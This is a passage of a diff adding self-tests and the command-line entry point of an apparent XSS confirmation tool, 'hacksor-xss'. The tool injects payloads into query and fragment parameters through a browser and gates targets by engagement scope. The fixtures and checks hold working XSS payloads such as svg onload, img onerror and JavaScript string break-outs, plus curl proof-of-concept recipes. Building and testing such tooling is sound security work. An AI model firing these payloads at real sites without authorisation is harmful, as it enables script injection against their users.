+    ck("replaces one param, keeps the other",
+       put(u, ("query", "x"), "P") == "https://h.test/a?x=P&y=2", put(u, ("query", "x"), "P"))
+    ck("adds a mined param", "z=P" in put(u, ("query", "z"), "P"))
+    ck("fragment is not re-encoded",
+       put(u, ("fragment", ""), "<svg onload=1>")
+       == "https://h.test/a?x=1&y=2#<svg onload=1>", put(u, ("fragment", ""), "<svg onload=1>"))
+    ck("query value is encoded", "%3Csvg" in put(u, ("query", "x"), "<svg>"))
+
+    print("the report and the recipe it hands the operator")
+    _f = [{"url": "http://h.test/js?q=1", "vector": "query", "parameter": "q",
+           "context": "js_string", "detail": "'", "payload": "';document.title=5;//",
+           "poc": "';alert(1);//", "attempt": 1, "candidates": 3, "dom_probe": {},
+           "proof_url": "http://h.test/js?q=%27%3Balert%281%29%3B%2F%2F"}]
+    rep = report(_f, [], "http://h.test/js?q=1")
+    rec = " ".join(l.strip().rstrip("\\").strip() for l in rep.splitlines()
+                   if "hacksor-findings add" in l or l.strip().startswith("--"))
+    toks = shlex.split(rec)   # raises if the quoting is broken
+    ck("the recipe survives shell parsing with a quote-laden payload",
+       toks[toks.index("--expect") + 1] == "';alert(1);//", rec)
+    ck("--poc is a runnable command, not a bare URL",
+       toks[toks.index("--poc") + 1].startswith("curl -s "), rec)
+    ck("a --control is emitted, so a pasted recipe can reach PROVEN",
+       "--control" in toks, rec)
+    _ctl = toks[toks.index("--control") + 1]
+    ck("...and the control is the request WITHOUT the payload",
+       shlex.split(_ctl)[-1] == "http://h.test/js?q=1", _ctl)
+    ck("...which is not the poc request",
+       toks[toks.index("--control") + 1] != toks[toks.index("--poc") + 1], rec)
+    ck("the label renders the detail in parens", "js_string (')" in rep, rep)
+    ck("no attempt line when the first payload won", "attempt :" not in rep, rep)
+    _f[0].update(attempt=3)
+    ck("...but there is one when a later payload won",
+       "attempt : 3 of 3" in report(_f, [], "u"))
+    ck("no legend when there is nothing to report",
+       "Confirmed means" not in report([], [], "u"), report([], [], "u"))
+    ck("...and none of the probe footer either",
+       "SERIALIZED DOM" not in report([], [], "u"))
+    ck("the label builder is used by notes too",
+       ctx_label("rcdata", "textarea") == "rcdata (textarea)")
+
+    # the fragment recipe had NO fixture here, which is exactly the surface
+    # that shipped broken: a curl poc cannot demonstrate a client-side sink
+    _g = [{"url": "http://h.test/frag", "vector": "fragment", "parameter": "",
+           "context": "html", "detail": "", "attempt": 2, "candidates": 2,
+           "payload": "<img src=x onerror=document.title=7>", "dom_probe": {},
+           "poc": "<img src=x onerror=alert(1)>", "nonce": 7,
+           "marker_url": "http://h.test/frag#<img src=x onerror=document.title=7>",
+           "proof_url": "http://h.test/frag#<img src=x onerror=alert(1)>"}]
+    grep = report(_g, [], "http://h.test/frag")
+    grec = " ".join(l.strip().rstrip("\\").strip() for l in grep.splitlines()
+                    if "hacksor-findings add" in l or l.strip().startswith("--"))
+    gt = shlex.split(grec)
+    ck("a fragment finding's poc is NOT a curl",
+       "curl" not in gt[gt.index("--poc") + 1], grec)
+    ck("...it is a browser run, because `#` never reaches the server",
+       gt[gt.index("--poc") + 1].startswith("hacksor-xss "), grec)
+    ck("...titled as DOM, not reflected", "DOM XSS" in gt[gt.index("-t") + 1], grec)
+    # the control must be a REAL negative: same page, same vector, no payload.
+    # A `--vector query` control was both a tautology (no params -> it exits
+    # before matching) and a false DISPROVEN (vulnerable q -> it matches).
+    _poc, _ctl = gt[gt.index("--poc") + 1], gt[gt.index("--control") + 1]
+    ck("the poc replays the recorded MARKER url, not a fresh scan",
+       "--probe" in _poc and "document.title=7" in _poc, _poc)
+    ck("the control is the SAME url and vector, payload removed",
+       "--probe" in _ctl and "#hx-control-no-payload" in _ctl, _ctl)
+    ck("...and carries no payload at all",
+       "onerror" not in _ctl and "document.title" not in _ctl, _ctl)
+    ck("the expect is this finding's nonce, not a report header",
+       gt[gt.index("--expect") + 1] == "7", grec)
+    ck("...so the control cannot satisfy it", "7" not in _ctl.split("#")[-1], _ctl)
+    ck("neither command is a curl",
+       "curl" not in _poc and "curl" not in _ctl, grec)
+    ck("...and it still survives shell parsing",
+       gt[gt.index("-u") + 1] == "http://h.test/frag#<img src=x onerror=alert(1)>", grec)
+
+    print("a stale browser context retries at once, a real fault backs off")
+    ck("a closed context is retried immediately",
+       stale_context("Camoufox POST /tabs failed: HTTP 500: browserContext.newPage: "
+                     "Target page, context or browser has been closed"))
+    ck("a half-started browser is NOT: it needs the backoff",
+       not stale_context('can\'t access property "delayedStartupPromise", '
+                         'window is null'))
+    ck("a refused target is NOT a stale context",
+       not stale_context("page.goto: NS_ERROR_CONNECTION_REFUSED"))
+    ck("nor is an unexplained 500",
+       not stale_context("Camoufox POST /tabs failed: HTTP 500"))
+
+    print("telling a dead target apart from a broken browser")
+    ck("the network cause is pulled out for the operator",
+       down_reason("Camoufox POST /tabs/9d43e5bf-3448/navigate failed: HTTP 500: "
+                   "page.goto: NS_ERROR_CONNECTION_REFUSED") ==
+       "NS_ERROR_CONNECTION_REFUSED")
+    ck("...and an unrecognised one does not invent a token",
+       down_reason("something odd happened") == "the connection failed")
+    ck("a refused connection is the target",
+       target_down("Camoufox POST /tabs/x/navigate failed: HTTP 500: "
+                   "page.goto: NS_ERROR_CONNECTION_REFUSED at http://h.test/"))
+    ck("an unresolvable host is the target",
+       target_down("page.goto: NS_ERROR_UNKNOWN_HOST"))
+    ck("a wedged browser is NOT the target",
+       not target_down("browserContext.newPage: Protocol error (Browser.newPage): "
+                       "can't access property \"delayedStartupPromise\", window is null"))
+    ck("a plain 500 with no cause is NOT blamed on the target",
+       not target_down("Camoufox POST /tabs failed: HTTP 500"))
+
+    print("the fragment cache-buster")
+    ck("a query vector is left alone", bust("https://h.test/a?x=1", "query")
+       == "https://h.test/a?x=1")
+    b1 = bust("https://h.test/a", "fragment")
+    ck("a fragment vector gets a changing query", "__hxcb=" in b1, b1)
+    ck("...different every call", b1 != bust("https://h.test/a", "fragment"))
+    ck("...and the existing query survives",
+       "x=1" in bust("https://h.test/a?x=1", "fragment"))
+
+    print("the oracle")
+    ck("marker is quote-free and space-free",
+       not set(marker_js(123)) & set("'\" "), marker_js(123))
+    ck("poc swaps in something a human sees",
+       poc("<svg onload=" + marker_js(7) + ">", 7) == "<svg onload=alert(1)>")
+    ck("a stale marker cannot match a fresh nonce", marker_js(1) != marker_js(2))
+
+    print("the scan loop, against a fake browser")
+    # The loop is the bug-prone part: canary -> matrix -> context -> payload ->
+    # confirm. A stub browser exercises all of it with no Camoufox and no target.
+    class Fake:
+        """Reflects whatever is injected through `tmpl`, and reports the marker
+        as fired only when the payload would really have executed."""
+
+        def __init__(self, tmpl, escape=False, fires=lambda h, n: False):
+            self.tmpl, self.escape, self.fires = tmpl, escape, fires
+            self.last = ""
+            self.visited = []
+
+        def __call__(self, *a, **k):
+            return self
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *e):
+            return False
+
+        def visit(self, url):
+            self.visited.append(url)
+            frag = urllib.parse.urlsplit(url).fragment
+            q = dict(urllib.parse.parse_qsl(urllib.parse.urlsplit(url).query,
+                                            keep_blank_values=True))
+            v = frag or (list(q.values())[0] if q else "")
+            v = urllib.parse.unquote(v)
+            if self.escape:
+                v = (v.replace("&", "&amp;").replace("<", "&lt;")
+                      .replace(">", "&gt;").replace('"', "&quot;"))
+            self.last = self.tmpl.replace("@V@", v)
+
+        def html(self):
+            return self.last
+
+        def ev(self, expr):
+            return None
+
+        def fired(self, nonce):
+            return self.fires(self.last, nonce)
+
+    real = globals()["Browser"]
+    try:
+        # raw reflection in html text: a tag payload must be found
+        globals()["Browser"] = Fake(
+            "<html><body><p>@V@</p></body></html>",
+            fires=lambda h, n: "<svg onload=document.title={}>".format(n) in h)
+        f, notes = scan("https://h.test/s?q=1", {"query"}, delay_ms=0)
+        ck("a raw html reflection is confirmed", len(f) == 1, (f, notes))
+        if f:
+            ck("...with the html context", f[0]["context"] == "html", f[0]["context"])
+            ck("...and the parameter named", f[0]["parameter"] == "q", f[0])
+            ck("...and a pasteable poc", "alert(1)" in f[0]["poc"], f[0]["poc"])
+            ck("...whose proof url carries it",
+               "alert(1)" in urllib.parse.unquote(f[0]["proof_url"]), f[0]["proof_url"])
+
+        # the same sink, html-escaped: nothing is expressible, and it says why
+        globals()["Browser"] = Fake("<html><p>@V@</p></html>", escape=True)
+        f, notes = scan("https://h.test/s?q=1", {"query"}, delay_ms=0)
+        ck("an escaped reflection yields no finding", f == [], f)
+        ck("...and says a character was the reason",
+           any("filtered character" in n or "escaped" in n for n in notes), notes)
+
+        # reflected, executes, but in a JS string
+        globals()["Browser"] = Fake(
+            "<html><script>var a='@V@';</script></html>",
+            fires=lambda h, n: "';document.title={};//".format(n) in h)
+        f, _ = scan("https://h.test/s?q=1", {"query"}, delay_ms=0)
+        ck("a JS string break-out is confirmed", len(f) == 1, f)
+        if f:
+            ck("...classified as js_string", f[0]["context"] == "js_string", f[0]["context"])
+
+        # not reflected at all
+        # a capped run that misses must SAY it was capped; silence here used to
+        # be indistinguishable from a clean sink
+        # the /unq shape: the DOM shows a quote, so the quoted break-out is
+        # tried first, but ONLY the quote-free one actually fires
+        globals()["Browser"] = Fake(
+            '<html><body><input value="@V@"></body></html>', escape=False,
+            fires=lambda h, n: 'value="><svg onload=document.title={}>'.format(n) in h)
+        f, notes = scan("https://h.test/s?q=1", {"query"}, delay_ms=0, limit=1)
+        ck("a run capped before the winning payload is NOT silent",
+           f == [] and notes and "max-payloads" in notes[0], (f, notes))
+        ck("...and it says the result is not clean",
+           notes and "NOT a clean result" in notes[0], notes)
+        f2, n2 = scan("https://h.test/s?q=1", {"query"}, delay_ms=0)
+        ck("...while the same sink uncapped is confirmed", len(f2) == 1, (f2, n2))
+
+        globals()["Browser"] = Fake("<html><p>nothing</p></html>")
+        f, notes = scan("https://h.test/s?q=1", {"query"}, delay_ms=0)
+        ck("an unreflected param is a note, not a finding",
+           f == [] and any("not reflected" in n for n in notes), (f, notes))
+
+        # a fragment sink, and the stale-marker trap: `fires` ignores the nonce,
+        # so a run that compared against a constant would report a false hit.
+        globals()["Browser"] = Fake(
+            "<html><p>@V@</p></html>",
+            fires=lambda h, n: "<svg onload=document.title=999999>" in h)
+        f, _ = scan("https://h.test/app", {"fragment"}, delay_ms=0)
+        ck("a marker that is not THIS attempt's nonce is not a finding", f == [], f)
+
+        # no points
+        f, notes = scan("https://h.test/app", {"query"}, delay_ms=0)
+        ck("no injection points is a note", f == [] and notes, (f, notes))
+    finally:
+        globals()["Browser"] = real
+
+    print("\n" + ("FAILED: " + ", ".join(bad) if bad else "all checks passed"))
+    return 1 if bad else 0
+
+
+def main():
+    ap = argparse.ArgumentParser(
+        prog="hacksor-xss",
+        description="Context-aware reflected/DOM XSS confirmation through Camoufox.")
+    ap.add_argument("-u", "--url", help="target URL, with its parameters")
+    ap.add_argument("-p", "--params", default="",
+                    help="extra parameter names to test even if absent (comma-separated)")
+    ap.add_argument("--vector", default="query,fragment",
+                    help="query,fragment (default both)")
+    ap.add_argument("--delay", type=int, default=300,
+                    help="ms between navigations (default 300)")
+    ap.add_argument("--max-payloads", type=int, default=0,
+                    help="cap attempts per context (0 = every expressible payload)")
+    ap.add_argument("-e", "--engagement", help="engagement dir, for its Scope section")
+    ap.add_argument("-o", "--output", help="write JSON findings here")
+    ap.add_argument("--json", action="store_true", help="print JSON instead of a report")
+    ap.add_argument("--selftest", action="store_true", help="run the built-in checks")
+    ap.add_argument("--probe", action="store_true",
+                    help="load -u once in the browser and print document.title; "
+                         "the evidence command for a DOM finding")
+    a = ap.parse_args()
+
+    if a.selftest:
+        raise SystemExit(selftest())
+    if not a.url:
+        ap.error("-u/--url is required")
+    if a.probe:
+        # Load ONE url and report the title. A DOM finding cannot be evidenced
+        # by curl (the fragment never leaves the client) and should not be
+        # evidenced by re-running the scanner: that picks a fresh nonce, never
+        # visits the recorded proof_url, and proves only that the sink exists
+        # somewhere on the page. This loads the exact URL and reports what the
+        # document became, which is differential-able against the same URL
+        # carrying a harmless fragment.
+        # Gate the URL WITHOUT its fragment. The gate scans for host-like
+        # tokens anywhere in the string, and a DOM payload contains them:
+        # `#<img src=x onerror=document.title=N>` was refused as "out of scope:
+        # document.title". A fragment never leaves the client, so it cannot
+        # change which host is contacted and has no business in a scope
+        # decision. Everything that IS sent still goes through the gate.
+        gate_or_die(urllib.parse.urlsplit(a.url)._replace(fragment="").geturl(),
+                    a.engagement)
+        try:
+            with Browser(a.delay) as br:
+                br.visit(a.url)
+                time.sleep(1.0)
+                print(br.ev("document.title") or "")
+        except Exception as e:
+            if target_down(e):
+                die("hacksor-xss: the target did not answer: {} ({}).".format(
+                    a.url, down_reason(e)), 3)
+            die("hacksor-xss: the browser failed: {}: {}".format(type(e).__name__, e), 3)
+        raise SystemExit(0)
+
+    want = set(v.strip() for v in a.vector.split(",") if v.strip())
+    unknown = want - {"query", "fragment"}
+    if unknown:
+        die("hacksor-xss: unknown vector(s): {}".format(", ".join(sorted(unknown))))
+
+    gate_or_die(a.url, a.engagement)
+
+    extra = [p.strip() for p in a.params.split(",") if p.strip()]
+    try:
+        findings, notes = scan(a.url, want, extra, a.delay, a.max_payloads)
+    except KeyboardInterrupt:
+        die("hacksor-xss: interrupted", 130)
+    except Exception as e:
+        # The browser daemon raises hacksor-intel's Refused, which is not ours
+        # to catch by type. Whatever it is, the operator wants one line.
+        if target_down(e):
+            die("hacksor-xss: the target did not answer: {} ({}).\n"
+                "The browser is fine; check the host is up and reachable from "
+                "in here.".format(a.url, down_reason(e)), 3)
+        die("hacksor-xss: the browser failed: {}: {}".format(type(e).__name__, e), 3)
+
+    if a.output:
+        with open(a.output, "w") as f:
+            json.dump({"target": a.url, "findings": findings, "notes": notes}, f, indent=2)
+        log("wrote {}".format(a.output))
+    if a.json:
+        print(json.dumps({"target": a.url, "findings": findings, "notes": notes}, indent=2))
+    else:
+        print(report(findings, notes, a.url))
+    raise SystemExit(0 if findings or not notes else 0)
+
+
+if __name__ == "__main__":
+    main()
